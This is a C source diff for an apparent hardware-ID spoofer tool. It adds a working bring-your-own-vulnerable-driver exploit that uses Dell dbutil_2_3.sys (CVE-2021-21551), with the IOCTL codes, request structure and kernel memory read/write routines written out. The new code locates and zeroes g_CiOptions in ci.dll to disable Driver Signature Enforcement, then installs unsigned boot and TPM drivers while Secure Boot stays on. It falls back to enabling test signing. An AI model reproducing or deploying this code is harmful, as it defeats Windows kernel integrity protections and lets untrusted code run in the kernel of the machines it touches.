@@ -693,7 +693,7 @@ static void FlushNetworkState(void)
  *  BYOVD + DSE Bypass + Boot Driver
  * ================================================================ */
 
-typedef enum { VULN_RTKIO, VULN_NAL, VULN_AMI, VULN_NONE } VULN_DRIVER_TYPE;
+typedef enum { VULN_RTKIO, VULN_NAL, VULN_AMI, VULN_DBUTIL, VULN_NONE } VULN_DRIVER_TYPE;
 static VULN_DRIVER_TYPE g_VulnType = VULN_NONE;
 static HANDLE g_hDev = INVALID_HANDLE_VALUE;
 
@@ -746,6 +746,24 @@ static DWORD g_RtkioWorkingIoctl = 0;
 #define IOCTL_AMI_UNMAP  CTL_CODE(0x22, 0x821, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_AMI_MAP2   CTL_CODE(0x22, 0xA02, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_AMI_UNMAP2 CTL_CODE(0x22, 0xA03, METHOD_BUFFERED, FILE_ANY_ACCESS)
+
+/* Dell dbutil_2_3.sys — CVE-2021-21551: kernel VA read/write via MDL (no MmMapIoSpace, no PFN risk) */
+#define DBUTIL_DEVICE_NAME  L"\\\\.\\DBUtil_2_3"
+#define DBUTIL_SERVICE_NAME L"DBUtil_2_3"
+#define IOCTL_DBUTIL_READ   0x9B0C1EC8
+#define IOCTL_DBUTIL_WRITE  0x9B0C1ECC
+
+#pragma pack(push,1)
+typedef struct _DBUTIL_RW_REQUEST {
+    ULONG64 Pad0;
+    ULONG64 Address;
+    ULONG64 Offset;
+    ULONG64 Pad1;
+    UCHAR   Data[8];
+} DBUTIL_RW_REQUEST;
+#pragma pack(pop)
+
+static BOOL g_DbutilKvaSupport = FALSE;
 
 /* RTKIO direct read/write IOCTLs (some versions support these instead of map) */
 #define IOCTL_RTKIO_READ  CTL_CODE(0x8000, 0x802, METHOD_BUFFERED, FILE_ANY_ACCESS)
@@ -881,6 +899,56 @@ static BOOL NalTestKva(void)
     }
     /* Skip MAP diagnostic — MmMapIoSpace on RAM causes PFN_LIST_CORRUPT */
     LogInfo(L"NalTestKva: KVA read failed (val=%u), patch may not be applied", ver);
+    g_PhysDbg = FALSE;
+    return FALSE;
+}
+
+/* Dell dbutil_2_3.sys kernel VA read/write — uses MDL-based mapping internally,
+   no MmMapIoSpace on RAM, no PFN corruption risk */
+static BOOL DbutilKernelRead4(ULONG_PTR kernelVA, PULONG pValue)
+{
+    if (g_hDev == INVALID_HANDLE_VALUE || g_VulnType != VULN_DBUTIL) return FALSE;
+    DBUTIL_RW_REQUEST req = {0};
+    req.Address = kernelVA;
+    req.Offset  = 0;
+    DWORD ret = 0;
+    BOOL ok = DeviceIoControl(g_hDev, IOCTL_DBUTIL_READ, &req, sizeof(req), &req, sizeof(req), &ret, NULL);
+    if (!ok) {
+        if (g_PhysDbg) LogInfo(L"DbutilKRead4(%llX): FAIL err=%lu ret=%lu", (ULONG64)kernelVA, GetLastError(), ret);
+        return FALSE;
+    }
+    if (pValue) *pValue = *(ULONG*)req.Data;
+    return TRUE;
+}
+
+static BOOL DbutilKernelWrite4(ULONG_PTR kernelVA, ULONG value)
+{
+    if (g_hDev == INVALID_HANDLE_VALUE || g_VulnType != VULN_DBUTIL) return FALSE;
+    DBUTIL_RW_REQUEST req = {0};
+    req.Address = kernelVA;
+    req.Offset  = 0;
+    *(ULONG*)req.Data = value;
+    DWORD ret = 0;
+    if (!DeviceIoControl(g_hDev, IOCTL_DBUTIL_WRITE, &req, sizeof(req), &req, sizeof(req), &ret, NULL)) {
+        if (g_PhysDbg) LogInfo(L"DbutilKWrite4(%llX): FAIL err=%lu", (ULONG64)kernelVA, GetLastError());
+        return FALSE;
+    }
+    return TRUE;
+}
+
+static BOOL DbutilTestKva(void)
+{
+    g_PhysDbg = TRUE;
+    ULONG ver = 0;
+    BOOL ok = DbutilKernelRead4(0xFFFFF7800000026C, &ver);
+    LogInfo(L"DbutilTestKva: read=%s val=%u (expect 10)", ok?L"OK":L"FAIL", ver);
+    if (ok && ver == 10) {
+        g_DbutilKvaSupport = TRUE;
+        LogOk(L"DBUtil kernel VA read OK (NtMajorVersion=%u)", ver);
+        g_PhysDbg = FALSE;
+        return TRUE;
+    }
+    LogInfo(L"DbutilTestKva: KVA read failed (val=%u)", ver);
     g_PhysDbg = FALSE;
     return FALSE;
 }
@@ -1983,15 +2051,18 @@ static BOOL DirectDSEBypass(void)
     LogInfo(L"DirectDSE: %d candidate g_CiOptions RVAs from CiInitialize", nCand);
     if (!nCand) { LogFail(L"DirectDSE: no candidate RVAs"); return FALSE; }
 
-    /* NAL kernel VA path: read/write ci.dll directly — no DTB, no MmMapIoSpace, no PFN risk */
-    if (g_NalKvaSupport) {
-        LogInfo(L"DirectDSE: using NAL kernel VA path (zero PFN risk)");
+    /* DBUtil or NAL kernel VA path: read/write ci.dll directly — no DTB, no MmMapIoSpace, no PFN risk */
+    BOOL useDbutil = (g_DbutilKvaSupport && g_VulnType == VULN_DBUTIL);
+    BOOL useNalKva = (g_NalKvaSupport && g_VulnType == VULN_NAL);
+    if (useDbutil || useNalKva) {
+        LogInfo(L"DirectDSE: using %s kernel VA path (zero PFN risk)", useDbutil ? L"DBUtil" : L"NAL");
         ULONG_PTR ciOptionsRVA = 0;
         for (int i = 0; i < nCand; i++) {
             ULONG_PTR va = g_CiBase + candidateRVAs[i];
             ULONG val = 0;
-            if (!NalKernelRead4(va, &val)) {
-                LogInfo(L"DirectDSE: NalKernelRead4(%llX) failed for RVA %llX", (ULONG64)va, (ULONG64)candidateRVAs[i]);
+            BOOL readOk = useDbutil ? DbutilKernelRead4(va, &val) : NalKernelRead4(va, &val);
+            if (!readOk) {
+                LogInfo(L"DirectDSE: KernelRead4(%llX) failed for RVA %llX", (ULONG64)va, (ULONG64)candidateRVAs[i]);
                 continue;
             }
             LogInfo(L"DirectDSE: candidate RVA=%llX VA=%llX val=0x%X", (ULONG64)candidateRVAs[i], (ULONG64)va, val);
@@ -2004,15 +2075,18 @@ static BOOL DirectDSEBypass(void)
                 break;
             }
         }
-        if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions not found among %d candidates (NAL KVA)", nCand); return FALSE; }
+        if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions not found among %d candidates (KVA)", nCand); return FALSE; }
 
-        if (!NalKernelWrite4(g_CiOptionsVA, 0)) { LogFail(L"DirectDSE: NalKernelWrite4 failed"); return FALSE; }
+        BOOL writeOk = useDbutil ? DbutilKernelWrite4(g_CiOptionsVA, 0) : NalKernelWrite4(g_CiOptionsVA, 0);
+        if (!writeOk) { LogFail(L"DirectDSE: KernelWrite4 failed"); return FALSE; }
         ULONG check = 0xFFFF;
-        NalKernelRead4(g_CiOptionsVA, &check);
+        if (useDbutil) DbutilKernelRead4(g_CiOptionsVA, &check);
+        else NalKernelRead4(g_CiOptionsVA, &check);
         if (check != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check); return FALSE; }
 
         g_DsePatched = TRUE;
-        LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via NAL kernel VA", g_CiOptionsOrig);
+        LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via %s kernel VA",
+            g_CiOptionsOrig, useDbutil ? L"DBUtil" : L"NAL");
         return TRUE;
     }
 
@@ -2061,7 +2135,9 @@ static BOOL DirectDSEBypass(void)
 static void DirectDSERestore(void)
 {
     if (!g_DsePatched) return;
-    if (g_NalKvaSupport && g_CiOptionsVA) {
+    if (g_DbutilKvaSupport && g_CiOptionsVA) {
+        DbutilKernelWrite4(g_CiOptionsVA, g_CiOptionsOrig);
+    } else if (g_NalKvaSupport && g_CiOptionsVA) {
         NalKernelWrite4(g_CiOptionsVA, g_CiOptionsOrig);
     } else if (g_CiOptionsPA) {
         PhysWrite(g_CiOptionsPA, &g_CiOptionsOrig, 4);
@@ -2216,10 +2292,12 @@ static void UnloadVulnDriver(void)
     case VULN_RTKIO: SvcUnload(RTKIO_SERVICE_NAME); break;
     case VULN_NAL: SvcUnload(NAL_SERVICE_NAME); break;
     case VULN_AMI: SvcUnload(AMI_SERVICE_NAME); break;
+    case VULN_DBUTIL: SvcUnload(DBUTIL_SERVICE_NAME); break;
     default: break;
     }
     g_VulnType=VULN_NONE;
     g_NalKvaSupport=FALSE;
+    g_DbutilKvaSupport=FALSE;
 }
 
 /* ================================================================
@@ -2629,6 +2707,72 @@ static DWORD WINAPI ThreadUninstall(LPVOID lpParam)
     return 0;
 }
 
+/* Try DSE bypass via Dell dbutil_2_3.sys: load vuln driver → patch g_CiOptions → install
+   unsigned boot driver → restore g_CiOptions → unload vuln driver.
+   Returns TRUE if boot driver was installed, FALSE if dbutil not available or failed. */
+static BOOL TryDbutilDSEInstall(LPCWSTR bootDriverSrc, LPCWSTR svcName, LPCWSTR destFilename)
+{
+    WCHAR tmpDir[MAX_PATH];
+    GetTempDriverDir(tmpDir, MAX_PATH);
+    WCHAR dbutilPath[MAX_PATH];
+    swprintf_s(dbutilPath, MAX_PATH, L"%sdbutil_2_3.sys", tmpDir);
+
+    HRSRC hRes = FindResourceW(g_hInst, MAKEINTRESOURCE(IDR_DBUTIL_SYS), RT_RCDATA);
+    if (!hRes) {
+        LogInfo(L"DBUtil: driver not embedded, skipping BYOVD path");
+        DeleteFileW(dbutilPath);
+        return FALSE;
+    }
+    if (!ExtractResource(IDR_DBUTIL_SYS, dbutilPath)) {
+        LogFail(L"DBUtil: extraction failed");
+        return FALSE;
+    }
+
+    LogInfo(L"DBUtil: loading Dell dbutil_2_3.sys...");
+    if (!TryLoadVulnDriver(tmpDir, L"dbutil_2_3.sys", DBUTIL_SERVICE_NAME, DBUTIL_DEVICE_NAME, VULN_DBUTIL)) {
+        LogFail(L"DBUtil: driver load/device open failed");
+        DeleteFileW(dbutilPath);
+        return FALSE;
+    }
+
+    LogInfo(L"DBUtil: testing kernel VA access...");
+    if (!DbutilTestKva()) {
+        LogFail(L"DBUtil: kernel VA test failed — driver may be blocked or IOCTL mismatch");
+        UnloadVulnDriver();
+        DeleteFileW(dbutilPath);
+        return FALSE;
+    }
+
+    LogInfo(L"DBUtil: finding ci.dll module base...");
+    FindModuleBases();
+    if (!g_CiBase || !g_CiSize) {
+        LogFail(L"DBUtil: ci.dll base not found");
+        UnloadVulnDriver();
+        DeleteFileW(dbutilPath);
+        return FALSE;
+    }
+
+    LogInfo(L"DBUtil: patching g_CiOptions via kernel VA...");
+    if (!DirectDSEBypass()) {
+        LogFail(L"DBUtil: DSE bypass failed");
+        UnloadVulnDriver();
+        DeleteFileW(dbutilPath);
+        return FALSE;
+    }
+
+    LogOk(L"DBUtil: DSE disabled — installing unsigned boot driver...");
+    BOOL installed = InstallBootDriverSimple(bootDriverSrc, svcName, destFilename);
+    if (!installed)
+        LogFail(L"DBUtil: boot driver install failed (DSE was disabled)");
+    else
+        LogOk(L"DBUtil: boot driver installed with Secure Boot ON (no test signing needed!)");
+
+    DirectDSERestore();
+    UnloadVulnDriver();
+    DeleteFileW(dbutilPath);
+    return installed;
+}
+
 /* ================================================================
  *  Worker Threads
  * ================================================================ */
@@ -2656,7 +2800,15 @@ static DWORD ThreadBootDriverInstallInner(void)
         return 1;
     }
 
-    /* Phase 1: Enable test signing (DSE bypass tanpa BYOVD — no PFN risk) */
+    /* Phase 1: Try DBUtil DSE bypass first (Secure Boot ON, no test signing) */
+    LogInfo(L"Trying DBUtil BYOVD DSE bypass (keeps Secure Boot ON)...");
+    if (TryDbutilDSEInstall(spooferPath, L"hwidsvc", L"hwidsvc.sys")) {
+        LogOk(L"Boot driver installed via DBUtil DSE bypass!");
+        goto do_registry_spoof;
+    }
+
+    /* Phase 1b: Fallback to test signing */
+    LogInfo(L"DBUtil unavailable — falling back to test signing...");
     LogInfo(L"Enabling test signing (bcdedit)...");
     if (!EnableTestSigning()) {
         LogFail(L"Test signing gagal — pastikan Secure Boot OFF di BIOS");
@@ -2670,6 +2822,7 @@ static DWORD ThreadBootDriverInstallInner(void)
         goto cleanup_files;
     }
 
+do_registry_spoof:
     /* Phase 3: Permanent registry spoof */
     if (!LoadSpoofConfig()) { GenerateSpoofConfig(); SaveSpoofConfig(); }
     SpoofSmbiosRegistry();
@@ -2683,7 +2836,7 @@ static DWORD ThreadBootDriverInstallInner(void)
     FlushNetworkState();
 
     LogOk(L"Boot driver + registry spoof complete!");
-    LogInfo(L"RESTART PC untuk aktivasi driver (test signing + SecureBoot akan disembunyikan oleh driver)");
+    LogInfo(L"RESTART PC untuk aktivasi driver");
     g_MoboLocked = TRUE;
     InvalidateRect(g_hWnd, NULL, FALSE);
 
@@ -2750,12 +2903,17 @@ static DWORD WINAPI ThreadTpmSpoof(LPVOID lpParam)
         swprintf_s(tpmPath, MAX_PATH, L"%shwid_tpm.sys", tmpDir);
 
         if (ExtractResource(IDR_TPM_SYS, tpmPath)) {
-            LogInfo(L"[6/6] Enabling test signing + installing TPM boot driver...");
-            EnableTestSigning();
-            if (InstallBootDriverSimple(tpmPath, L"hwidtpm", L"hwidtpm.sys"))
-                LogOk(L"TPM boot driver installed: hwidtpm");
-            else
-                LogFail(L"[6/6] TPM boot driver install gagal");
+            LogInfo(L"[6/6] Trying DBUtil DSE bypass for TPM driver...");
+            if (!TryDbutilDSEInstall(tpmPath, L"hwidtpm", L"hwidtpm.sys")) {
+                LogInfo(L"[6/6] DBUtil unavailable — falling back to test signing...");
+                EnableTestSigning();
+                if (InstallBootDriverSimple(tpmPath, L"hwidtpm", L"hwidtpm.sys"))
+                    LogOk(L"TPM boot driver installed: hwidtpm");
+                else
+                    LogFail(L"[6/6] TPM boot driver install gagal");
+            } else {
+                LogOk(L"TPM boot driver installed via DBUtil DSE!");
+            }
         }
         DeleteFileW(tpmPath);
         RemoveDirectoryW(tmpDir);
@@ -2808,12 +2966,17 @@ static DWORD WINAPI ThreadPermanentSpoof(LPVOID lpParam)
         swprintf_s(spooferPath, MAX_PATH, L"%shwid_spoofer.sys", tmpDir);
 
         if (ExtractResource(IDR_SPOOFER_SYS, spooferPath)) {
-            LogInfo(L"[3/9] Enabling test signing + installing boot driver...");
-            EnableTestSigning();
-            if (InstallBootDriverSimple(spooferPath, L"hwidsvc", L"hwidsvc.sys"))
-                LogOk(L"Boot driver installed (restart PC untuk aktivasi)");
-            else
-                LogFail(L"[3/9] Boot driver install gagal");
+            LogInfo(L"[3/9] Trying DBUtil DSE bypass for boot driver...");
+            if (!TryDbutilDSEInstall(spooferPath, L"hwidsvc", L"hwidsvc.sys")) {
+                LogInfo(L"[3/9] DBUtil unavailable — falling back to test signing...");
+                EnableTestSigning();
+                if (InstallBootDriverSimple(spooferPath, L"hwidsvc", L"hwidsvc.sys"))
+                    LogOk(L"Boot driver installed (restart PC untuk aktivasi)");
+                else
+                    LogFail(L"[3/9] Boot driver install gagal");
+            } else {
+                LogOk(L"Boot driver installed via DBUtil DSE bypass!");
+            }
         }
         DeleteFileW(spooferPath);
         RemoveDirectoryW(tmpDir);
